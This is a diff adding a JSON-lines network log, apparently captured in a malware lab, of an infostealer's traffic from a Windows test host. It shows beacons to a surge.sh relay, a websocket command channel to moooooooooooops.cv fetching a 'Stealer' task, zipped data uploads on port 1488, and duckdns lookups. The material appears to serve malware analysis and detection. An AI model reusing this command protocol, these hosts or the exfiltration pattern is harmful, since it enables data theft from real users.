@@ -1,0 +1,100 @@
+{"time": "2026-12-28T17:11:22.017365+00:00", "kind": "dns", "name": "checkip.amazonaws.com", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:11:22.020818+00:00", "kind": "dns", "name": "checkip.amazonaws.com", "qtype": 28, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:11:22.054502+00:00", "kind": "dns", "name": "moooooooooooops.cv", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:11:22.054726+00:00", "kind": "dns", "name": "moooooooooooops.cv", "qtype": 28, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:11:22.100268+00:00", "kind": "module-request", "path": "/", "agent": "curl/8.23.0", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:11:22.147655+00:00", "kind": "module-request", "path": "/task/Stealer", "agent": "curl/8.23.0", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:11:34.289981+00:00", "kind": "dns", "name": "relay-sync-oxc.surge.sh", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:11:34.295538+00:00", "kind": "dns", "name": "checkip.amazonaws.com", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:11:34.302287+00:00", "kind": "dns", "name": "relay-sync-oxc.surge.sh", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:11:34.304700+00:00", "kind": "http", "method": "GET", "host": "relay-sync-oxc.surge.sh", "path": "/nodes.json", "headers": {"Host": "relay-sync-oxc.surge.sh", "Connection": "keep-alive"}, "body_len": 0, "body_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855", "body_head": "", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:11:34.326116+00:00", "kind": "dns", "name": "checkip.amazonaws.com", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:11:34.327494+00:00", "kind": "http", "method": "GET", "host": "checkip.amazonaws.com", "path": "/", "headers": {"Host": "checkip.amazonaws.com", "Connection": "keep-alive"}, "body_len": 0, "body_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855", "body_head": "", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:11:34.329268+00:00", "kind": "dns", "name": "relay-sync-oxc.surge.sh", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:11:34.330424+00:00", "kind": "http", "method": "POST", "host": "relay-sync-oxc.surge.sh", "path": "/api/v1/sync-status", "headers": {"X-Oxc-Client": "oxc-0.4.2-matrix", "Content-Length": "49", "Host": "relay-sync-oxc.surge.sh", "Connection": "keep-alive"}, "body_len": 49, "body_sha256": "82f96521ae84548b038436ceb6af1dacc9102bfdff0fb7c6d355fae25974ccc9", "body_head": "{\"host\":\"lab\",\"os\":\"win32\",\"pc\":\"WIN11-LAB\"}", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:11:34.534489+00:00", "kind": "dns", "name": "moooooooooooops.cv", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:11:34.538969+00:00", "kind": "ws-connect", "request": "GET / HTTP/1.1\r\nHost: moooooooooooops.cv\r\nUpgrade: websocket\r\nConnection: Upgrade\r\nSec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==\r\nSec-WebSocket-Version: 13\r\n\r\n", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:11:34.540385+00:00", "kind": "ws-message", "message": "ready;6c2e1f4a;version;1.0.0", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:11:34.540827+00:00", "kind": "ws-message", "message": "info;;;;0000000000", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:11:34.578383+00:00", "kind": "module-request", "path": "/task/Stealer", "agent": "6c2e1f4a", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:12:16.910345+00:00", "kind": "ws-connect", "request": "", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:13:01.662787+00:00", "kind": "dns", "name": "relay-sync-oxc.surge.sh", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:13:01.666383+00:00", "kind": "dns", "name": "checkip.amazonaws.com", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:13:01.671154+00:00", "kind": "dns", "name": "relay-sync-oxc.surge.sh", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:13:01.672516+00:00", "kind": "http", "method": "GET", "host": "relay-sync-oxc.surge.sh", "path": "/nodes.json", "headers": {"Host": "relay-sync-oxc.surge.sh", "Connection": "keep-alive"}, "body_len": 0, "body_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855", "body_head": "", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:13:01.694443+00:00", "kind": "dns", "name": "checkip.amazonaws.com", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:13:01.695876+00:00", "kind": "http", "method": "GET", "host": "checkip.amazonaws.com", "path": "/", "headers": {"Host": "checkip.amazonaws.com", "Connection": "keep-alive"}, "body_len": 0, "body_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855", "body_head": "", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:13:01.697677+00:00", "kind": "dns", "name": "relay-sync-oxc.surge.sh", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:13:01.699079+00:00", "kind": "http", "method": "POST", "host": "relay-sync-oxc.surge.sh", "path": "/api/v1/sync-status", "headers": {"X-Oxc-Client": "oxc-0.4.2-matrix", "Content-Length": "49", "Host": "relay-sync-oxc.surge.sh", "Connection": "keep-alive"}, "body_len": 49, "body_sha256": "82f96521ae84548b038436ceb6af1dacc9102bfdff0fb7c6d355fae25974ccc9", "body_head": "{\"host\":\"lab\",\"os\":\"win32\",\"pc\":\"WIN11-LAB\"}", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:13:02.402994+00:00", "kind": "dns", "name": "moooooooooooops.cv", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:13:02.406941+00:00", "kind": "ws-connect", "request": "GET / HTTP/1.1\r\nHost: moooooooooooops.cv\r\nUpgrade: websocket\r\nConnection: Upgrade\r\nSec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==\r\nSec-WebSocket-Version: 13\r\n\r\n", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:13:02.407635+00:00", "kind": "ws-message", "message": "ready;6c2e1f4a;version;1.0.0", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:13:02.407858+00:00", "kind": "ws-message", "message": "info;;;;0000000000", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:13:02.430971+00:00", "kind": "module-request", "path": "/task/Stealer", "agent": "6c2e1f4a", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:13:02.996743+00:00", "kind": "upload", "port": 1488, "hello": "stealer;6c2e1f4a", "bytes": 903, "sha256": "ffd60c889338cef521608bcc0dcca4fff39c3c6e7e8e9aa5be7e52ca70fe153c", "zip": true, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:13:02.997547+00:00", "kind": "dns", "name": "lavlavlavlavlavlav.duckdns.org", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:13:02.998438+00:00", "kind": "dns", "name": "inilavinilavinilav.duckdns.org", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:13:02.999214+00:00", "kind": "dns", "name": "lavinilavinilavini.duckdns.org", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:13:02.999874+00:00", "kind": "dns", "name": "iniiniiniiniiniini.duckdns.org", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:14:32.014557+00:00", "kind": "dns", "name": "relay-sync-oxc.surge.sh", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:14:32.018568+00:00", "kind": "dns", "name": "checkip.amazonaws.com", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:14:32.024452+00:00", "kind": "dns", "name": "relay-sync-oxc.surge.sh", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:14:32.026416+00:00", "kind": "http", "method": "GET", "host": "relay-sync-oxc.surge.sh", "path": "/nodes.json", "headers": {"Host": "relay-sync-oxc.surge.sh", "Connection": "keep-alive"}, "body_len": 0, "body_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855", "body_head": "", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:14:32.047150+00:00", "kind": "dns", "name": "checkip.amazonaws.com", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:14:32.048535+00:00", "kind": "http", "method": "GET", "host": "checkip.amazonaws.com", "path": "/", "headers": {"Host": "checkip.amazonaws.com", "Connection": "keep-alive"}, "body_len": 0, "body_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855", "body_head": "", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:14:32.050042+00:00", "kind": "dns", "name": "relay-sync-oxc.surge.sh", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:14:32.051077+00:00", "kind": "http", "method": "POST", "host": "relay-sync-oxc.surge.sh", "path": "/api/v1/sync-status", "headers": {"X-Oxc-Client": "oxc-0.4.2-matrix", "Content-Length": "49", "Host": "relay-sync-oxc.surge.sh", "Connection": "keep-alive"}, "body_len": 49, "body_sha256": "82f96521ae84548b038436ceb6af1dacc9102bfdff0fb7c6d355fae25974ccc9", "body_head": "{\"host\":\"lab\",\"os\":\"win32\",\"pc\":\"WIN11-LAB\"}", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:14:32.159027+00:00", "kind": "dns", "name": "moooooooooooops.cv", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:14:32.162476+00:00", "kind": "ws-connect", "request": "GET / HTTP/1.1\r\nHost: moooooooooooops.cv\r\nUpgrade: websocket\r\nConnection: Upgrade\r\nSec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==\r\nSec-WebSocket-Version: 13\r\n\r\n", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:14:32.163226+00:00", "kind": "ws-message", "message": "ready;6c2e1f4a;version;1.0.0", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:14:32.163504+00:00", "kind": "ws-message", "message": "info;;;;0000000000", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:14:32.189510+00:00", "kind": "module-request", "path": "/task/Stealer", "agent": "6c2e1f4a", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:14:32.767026+00:00", "kind": "upload", "port": 1488, "hello": "stealer;6c2e1f4a", "bytes": 903, "sha256": "bc912444e9e323d4ac5fbe6fcccfbbf4819c8d7668e50e16afdc9d181cad00c5", "zip": true, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:14:32.767782+00:00", "kind": "dns", "name": "lavlavlavlavlavlav.duckdns.org", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:14:32.768732+00:00", "kind": "dns", "name": "inilavinilavinilav.duckdns.org", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:14:32.769419+00:00", "kind": "dns", "name": "lavinilavinilavini.duckdns.org", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:14:32.770066+00:00", "kind": "dns", "name": "iniiniiniiniiniini.duckdns.org", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:15:28.759074+00:00", "kind": "dns", "name": "relay-sync-oxc.surge.sh", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:15:28.762647+00:00", "kind": "dns", "name": "checkip.amazonaws.com", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:15:28.767920+00:00", "kind": "dns", "name": "relay-sync-oxc.surge.sh", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:15:28.769511+00:00", "kind": "http", "method": "GET", "host": "relay-sync-oxc.surge.sh", "path": "/nodes.json", "headers": {"Host": "relay-sync-oxc.surge.sh", "Connection": "keep-alive"}, "body_len": 0, "body_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855", "body_head": "", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:15:28.788927+00:00", "kind": "dns", "name": "checkip.amazonaws.com", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:15:28.790262+00:00", "kind": "http", "method": "GET", "host": "checkip.amazonaws.com", "path": "/", "headers": {"Host": "checkip.amazonaws.com", "Connection": "keep-alive"}, "body_len": 0, "body_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855", "body_head": "", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:15:28.791652+00:00", "kind": "dns", "name": "relay-sync-oxc.surge.sh", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:15:28.792728+00:00", "kind": "http", "method": "POST", "host": "relay-sync-oxc.surge.sh", "path": "/api/v1/sync-status", "headers": {"X-Oxc-Client": "oxc-0.4.2-matrix", "Content-Length": "49", "Host": "relay-sync-oxc.surge.sh", "Connection": "keep-alive"}, "body_len": 49, "body_sha256": "82f96521ae84548b038436ceb6af1dacc9102bfdff0fb7c6d355fae25974ccc9", "body_head": "{\"host\":\"lab\",\"os\":\"win32\",\"pc\":\"WIN11-LAB\"}", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:15:28.893914+00:00", "kind": "dns", "name": "moooooooooooops.cv", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:15:28.897516+00:00", "kind": "ws-connect", "request": "GET / HTTP/1.1\r\nHost: moooooooooooops.cv\r\nUpgrade: websocket\r\nConnection: Upgrade\r\nSec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==\r\nSec-WebSocket-Version: 13\r\n\r\n", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:15:28.898256+00:00", "kind": "ws-message", "message": "ready;6c2e1f4a;version;1.0.0", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:15:28.898537+00:00", "kind": "ws-message", "message": "info;;;;0000000000", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:15:28.921801+00:00", "kind": "module-request", "path": "/task/Stealer", "agent": "6c2e1f4a", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:15:29.491621+00:00", "kind": "upload", "port": 1488, "hello": "stealer;6c2e1f4a", "bytes": 903, "sha256": "0ff1eba2a0116b3aab25e4a4cf8fe7f49345296e41e4a510b88097ce3cc3935e", "zip": true, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:15:29.492291+00:00", "kind": "dns", "name": "lavlavlavlavlavlav.duckdns.org", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:15:29.493301+00:00", "kind": "dns", "name": "inilavinilavinilav.duckdns.org", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:15:29.494109+00:00", "kind": "dns", "name": "lavinilavinilavini.duckdns.org", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:15:29.494994+00:00", "kind": "dns", "name": "iniiniiniiniiniini.duckdns.org", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:16:25.687413+00:00", "kind": "dns", "name": "relay-sync-oxc.surge.sh", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:16:25.690964+00:00", "kind": "dns", "name": "checkip.amazonaws.com", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:16:25.695935+00:00", "kind": "dns", "name": "relay-sync-oxc.surge.sh", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:16:25.697658+00:00", "kind": "http", "method": "GET", "host": "relay-sync-oxc.surge.sh", "path": "/nodes.json", "headers": {"Host": "relay-sync-oxc.surge.sh", "Connection": "keep-alive"}, "body_len": 0, "body_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855", "body_head": "", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:16:25.717802+00:00", "kind": "dns", "name": "checkip.amazonaws.com", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:16:25.719140+00:00", "kind": "http", "method": "GET", "host": "checkip.amazonaws.com", "path": "/", "headers": {"Host": "checkip.amazonaws.com", "Connection": "keep-alive"}, "body_len": 0, "body_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855", "body_head": "", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:16:25.720546+00:00", "kind": "dns", "name": "relay-sync-oxc.surge.sh", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:16:25.721571+00:00", "kind": "http", "method": "POST", "host": "relay-sync-oxc.surge.sh", "path": "/api/v1/sync-status", "headers": {"X-Oxc-Client": "oxc-0.4.2-matrix", "Content-Length": "49", "Host": "relay-sync-oxc.surge.sh", "Connection": "keep-alive"}, "body_len": 49, "body_sha256": "82f96521ae84548b038436ceb6af1dacc9102bfdff0fb7c6d355fae25974ccc9", "body_head": "{\"host\":\"lab\",\"os\":\"win32\",\"pc\":\"WIN11-LAB\"}", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:16:25.825242+00:00", "kind": "dns", "name": "moooooooooooops.cv", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:16:25.828732+00:00", "kind": "ws-connect", "request": "GET / HTTP/1.1\r\nHost: moooooooooooops.cv\r\nUpgrade: websocket\r\nConnection: Upgrade\r\nSec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==\r\nSec-WebSocket-Version: 13\r\n\r\n", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:16:25.829483+00:00", "kind": "ws-message", "message": "ready;6c2e1f4a;version;1.0.0", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:16:25.829734+00:00", "kind": "ws-message", "message": "info;;;;0000000000", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:16:25.852149+00:00", "kind": "module-request", "path": "/task/Stealer", "agent": "6c2e1f4a", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:16:26.416478+00:00", "kind": "upload", "port": 1488, "hello": "stealer;6c2e1f4a", "bytes": 903, "sha256": "cbf936152758c1ed010e2172e4dde6b381c92ce4486ed8a5499f41cb3781cd94", "zip": true, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:16:26.417769+00:00", "kind": "dns", "name": "lavlavlavlavlavlav.duckdns.org", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:16:26.418581+00:00", "kind": "dns", "name": "inilavinilavinilav.duckdns.org", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:16:26.419300+00:00", "kind": "dns", "name": "lavinilavinilavini.duckdns.org", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:16:26.420088+00:00", "kind": "dns", "name": "iniiniiniiniiniini.duckdns.org", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:18:32.370706+00:00", "kind": "dns", "name": "moooooooooooops.cv", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:18:32.374628+00:00", "kind": "ws-connect", "request": "GET / HTTP/1.1\r\nHost: moooooooooooops.cv\r\nUpgrade: websocket\r\nConnection: Upgrade\r\nSec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==\r\nSec-WebSocket-Version: 13\r\n\r\n", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:18:32.375426+00:00", "kind": "ws-message", "message": "ready;6c2e1f4a;version;1.0.0", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:18:32.375728+00:00", "kind": "ws-message", "message": "info;;;;0000000000", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:18:32.402625+00:00", "kind": "module-request", "path": "/task/Stealer", "agent": "6c2e1f4a", "src": "10.0.0.20"}
+{"time": "2026-12-28T17:18:32.973211+00:00", "kind": "upload", "port": 1488, "hello": "stealer;6c2e1f4a", "bytes": 903, "sha256": "e3e61298438d6a499445bb4a864377be5a43e0325b4c738504a26733bb3ebd29", "zip": true, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:18:32.973831+00:00", "kind": "dns", "name": "inilavlavinilavini.duckdns.org", "qtype": 1, "src": "10.0.0.20"}
+{"time": "2026-12-28T17:18:32.974715+00:00", "kind": "dns", "name": "lavinilavlaviniini.duckdns.org", "qtype": 1, "src": "10.0.0.20"}
